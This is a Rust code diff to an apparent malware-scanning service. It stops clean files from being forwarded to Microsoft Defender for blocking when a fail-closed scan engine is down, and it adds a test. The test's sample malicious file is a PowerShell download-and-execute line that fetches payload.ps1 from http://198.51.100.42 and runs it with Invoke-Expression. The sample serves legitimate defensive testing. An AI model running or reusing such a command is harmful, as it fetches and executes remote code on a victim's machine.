@@ -34,6 +34,7 @@ use uuid::Uuid;
 use crate::directional::is_forbidden_callback_ip;
 use crate::error::{CoreError, CoreResult};
 use crate::ingress::StrelkaScanEvent;
+use crate::release_scan::points_for_outages;
 use crate::tls_client::tls_connector;
 
 const REDACTED_SECRET: &str = "[REDACTED]";
@@ -2727,10 +2728,16 @@ impl SinkManager {
                     if is_restricted_for_siem_export(&eff_cls, markings.as_deref()) {
                         return false;
                     }
+                    // An engine that is down may say that every file is malicious.
+                    let for_outages = points_for_outages_of(&sub, &event.sha256, db);
+                    if for_outages > 0 && event.score.saturating_sub(for_outages) < *min_score {
+                        return false;
+                    }
                     let per_file = resolve_per_file_scores(&sub, Some(db));
                     if !per_file.is_empty() {
                         let sha_lower = event.sha256.trim().to_ascii_lowercase();
                         let direct_score = per_file.get(&sha_lower).copied().unwrap_or(0);
+                        let direct_score = direct_score.saturating_sub(for_outages);
                         if direct_score < *min_score {
                             debug!(
                                 sink_id = %config.id,
@@ -3221,6 +3228,19 @@ fn resolve_per_file_scores(sub: &Submission, db: Option<&Datastore>) -> HashMap<
         }
     }
     map
+}
+
+fn points_for_outages_of(sub: &Submission, sha256: &str, db: &Datastore) -> i32 {
+    let Ok(results) = db.get_results_batch(&sub.results) else {
+        // Then nobody knows whether something was found.
+        return i32::MAX;
+    };
+    let of_file = results
+        .values()
+        .filter(|it| it.sha256.eq_ignore_ascii_case(sha256.trim()));
+    of_file
+        .map(|it| points_for_outages(&it.sections))
+        .fold(0, i32::saturating_add)
 }
 
 fn section_tree_has_restricted_classification(
@@ -4798,6 +4818,35 @@ mod tests {
                 is_detection,
                 "{event_type}"
             );
+            assert!(manager.should_deliver_to_sink(&webhook("https://soar.example/"), &event));
+        }
+    }
+
+    /// Told to fail closed, it gives every file 1,000 points then. Defender would block them on every computer.
+    #[tokio::test]
+    async fn defender_does_not_block_files_because_an_engine_is_down() {
+        use gantry_services::ClamAvService;
+        let dir = tempfile::tempdir().unwrap();
+        let storage = gantry_store::Storage::open(dir.path(), Default::default()).unwrap();
+        let engine = crate::GantryEngine::with_defaults(storage);
+        engine.bootstrap().unwrap();
+        let down = ClamAvService::with_addr_fail_closed("127.0.0.1:1", true);
+        engine.registry().register_native(Arc::new(down));
+        let db = engine.db().clone();
+        let manager = SinkManager::with_datastore(Some(db.clone()));
+        let defender = mde_sink("https://au.api.security.microsoft.com");
+        let bad = b"powershell.exe -NoProfile -WindowStyle Hidden\n\
+            $wc = New-Object System.Net.WebClient\n\
+            Invoke-Expression ($wc.DownloadString('http://198.51.100.42/payload.ps1'))\n";
+        for (content, is_bad) in [(&b"Lunch is at noon."[..], false), (&bad[..], true)] {
+            let params = Default::default();
+            let done = engine.submit_and_wait(content.to_vec(), "a.txt", params, "admin");
+            let done = done.await.unwrap();
+            assert!(done.max_score >= 1000, "{}", done.max_score);
+            let file = db.get_file(&done.files[0].sha256).unwrap();
+            let event = SinkEvent::from_submission(&done, file.as_ref());
+            assert_eq!(event.event_type, "submission_completed");
+            assert_eq!(manager.should_deliver_to_sink(&defender, &event), is_bad);
             assert!(manager.should_deliver_to_sink(&webhook("https://soar.example/"), &event));
         }
     }
